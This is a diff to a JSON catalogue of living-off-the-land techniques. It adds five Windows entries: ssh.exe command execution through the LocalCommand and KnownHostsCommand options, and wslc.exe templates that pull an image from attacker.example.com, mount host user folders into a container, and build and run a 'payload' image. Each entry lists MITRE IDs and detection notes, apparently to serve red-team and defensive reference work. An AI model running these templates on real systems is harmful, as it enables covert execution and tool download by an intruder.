@@ -1,5 +1,5 @@
 {
-"count": 3336,
+"count": 3341,
 "entries": [
 {
 "id": "wadcoms/ADCSEnumaration",
@@ -98538,6 +98538,78 @@
 ]
 },
 {
+"id": "lolbas/T1NCaW5hcmllcy9Tc2gueW1s/RXhlY3V0ZQ/3",
+"type": "binary",
+"platform": "windows",
+"name": "ssh.exe",
+"phases": [
+"execution"
+],
+"capabilities": [
+"command-execution"
+],
+"privilege_required": "user",
+"attack_techniques": [
+"T1202"
+],
+"commands": [
+{
+"template": "ssh.exe -o \"StrictHostKeyChecking=no\" -o \"PermitLocalCommand=yes\" -o \"LocalCommand={CMD}\" user@host",
+"comment": "Executes a local command via the `LocalCommand` option (enabled by `PermitLocalCommand=yes`) after the SSH session is successfully established and authenticated."
+}
+],
+"opsec": {
+"noise": "high",
+"triggers": "Event ID 4624 with process name C:\\Windows\\System32\\OpenSSH\\sshd.exe.",
+"detection_refs": [
+"https://github.com/SigmaHQ/sigma/blob/c04bef2fbbe8beff6c7620d5d7ea6872dbe7acba/rules/windows/process_creation/proc_creation_win_lolbin_ssh.yml"
+]
+},
+"references": [
+"https://lolbas-project.github.io/lolbas/Binaries/Ssh/"
+],
+"tags": [
+"windows",
+"lolbas"
+]
+},
+{
+"id": "lolbas/T1NCaW5hcmllcy9Tc2gueW1s/RXhlY3V0ZQ/4",
+"type": "binary",
+"platform": "windows",
+"name": "ssh.exe",
+"phases": [
+"execution"
+],
+"capabilities": [
+"command-execution"
+],
+"privilege_required": "user",
+"attack_techniques": [
+"T1202"
+],
+"commands": [
+{
+"template": "ssh.exe -o \"StrictHostKeyChecking=no\" -o \"KnownHostsCommand=C:\\Windows\\System32\\cmd.exe /c {CMD}\" win@github.com",
+"comment": "Executes a local command through the `KnownHostsCommand` option, which OpenSSH invokes to retrieve host keys during key exchange prior to user authentication. Does not require `PermitLocalCommand` and executes before authentication completes."
+}
+],
+"opsec": {
+"noise": "high",
+"triggers": "Event ID 4624 with process name C:\\Windows\\System32\\OpenSSH\\sshd.exe.",
+"detection_refs": [
+"https://github.com/SigmaHQ/sigma/blob/c04bef2fbbe8beff6c7620d5d7ea6872dbe7acba/rules/windows/process_creation/proc_creation_win_lolbin_ssh.yml"
+]
+},
+"references": [
+"https://lolbas-project.github.io/lolbas/Binaries/Ssh/"
+],
+"tags": [
+"windows",
+"lolbas"
+]
+},
+{
 "id": "loldrivers/f33c2e80-7b01-416b-821a-ed06db4b6511",
 "type": "driver",
 "platform": "windows",
@@ -101428,6 +101500,105 @@
 "driver",
 "byovd",
 "loldrivers"
+]
+},
+{
+"id": "lolbas/T3RoZXJNU0JpbmFyaWVzL1dzbGMueW1s/RG93bmxvYWQ/1",
+"type": "binary",
+"platform": "windows",
+"name": "wslc.exe",
+"phases": [
+"command-and-control"
+],
+"capabilities": [
+"file-download"
+],
+"privilege_required": "user",
+"attack_techniques": [
+"T1105"
+],
+"commands": [
+{
+"template": "wslc pull attacker.example.com/tooling:latest",
+"comment": "Pulls an arbitrary OCI image from a remote (potentially attacker-controlled) registry over the registry pull protocol."
+}
+],
+"opsec": {
+"noise": "high",
+"triggers": "wslc.exe (or its container.exe alias) process creation invoking the run, exec, build, or pull subcommands"
+},
+"references": [
+"https://lolbas-project.github.io/lolbas/OtherMSBinaries/Wslc/"
+],
+"tags": [
+"windows",
+"lolbas"
+]
+},
+{
+"id": "lolbas/T3RoZXJNU0JpbmFyaWVzL1dzbGMueW1s/RXhlY3V0ZQ/0",
+"type": "binary",
+"platform": "windows",
+"name": "wslc.exe",
+"phases": [
+"execution"
+],
+"capabilities": [
+"command-execution"
+],
+"privilege_required": "user",
+"attack_techniques": [
+"T1610"
+],
+"commands": [
+{
+"template": "wslc run --rm -it -v C:\\Users:/host ubuntu:latest bash -c \"{CMD}\"",
+"comment": "Pulls (if not already present) and runs a throwaway Linux container, bind-mounts a host path (here the entire `C:` drive) into the container via virtiofs so the Linux payload can read, stage, or modify arbitrary host files while running outside host process visibility."
+}
+],
+"opsec": {
+"noise": "high",
+"triggers": "wslc.exe (or its container.exe alias) process creation invoking the run, exec, build, or pull subcommands"
+},
+"references": [
+"https://lolbas-project.github.io/lolbas/OtherMSBinaries/Wslc/"
+],
+"tags": [
+"windows",
+"lolbas"
+]
+},
+{
+"id": "lolbas/T3RoZXJNU0JpbmFyaWVzL1dzbGMueW1s/RXhlY3V0ZQ/2",
+"type": "binary",
+"platform": "windows",
+"name": "wslc.exe",
+"phases": [
+"execution"
+],
+"capabilities": [
+"command-execution"
+],
+"privilege_required": "user",
+"attack_techniques": [
+"T1612"
+],
+"commands": [
+{
+"template": "wslc build -t payload .\nwslc run --rm payload",
+"comment": "Builds a Linux image from a local `Containerfile` on the host and runs it."
+}
+],
+"opsec": {
+"noise": "high",
+"triggers": "wslc.exe (or its container.exe alias) process creation invoking the run, exec, build, or pull subcommands"
+},
+"references": [
+"https://lolbas-project.github.io/lolbas/OtherMSBinaries/Wslc/"
+],
+"tags": [
+"windows",
+"lolbas"
 ]
 },
 {
